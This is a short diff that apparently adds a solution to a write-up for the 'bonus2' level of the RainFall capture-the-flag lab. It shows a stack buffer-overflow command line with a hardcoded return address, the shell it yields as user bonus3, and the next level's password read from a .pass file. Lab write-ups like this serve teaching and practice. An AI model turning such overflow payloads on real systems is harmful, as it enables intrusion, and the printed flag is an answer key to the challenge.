@@ -129,3 +129,12 @@ undefined4 main(char **argv, char **envp)
     return uVar1;
 }
 ```
+
+```shell
+bonus2@RainFall:~$ ./bonus2 $(python -c "print 'A'*40") $(python -c "print 'B'*18 + '\x04\xf5\xff\xbf'")
+Hyvää päivää AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABBBBBBBBBBBBBBBBBB���
+$ whoami
+bonus3
+$ cat /home/user/bonus3/.pass
+71d449df0f960b36e0055eb58c14d0f5d0ddc0b35328d657f91cf0df15910587
+```
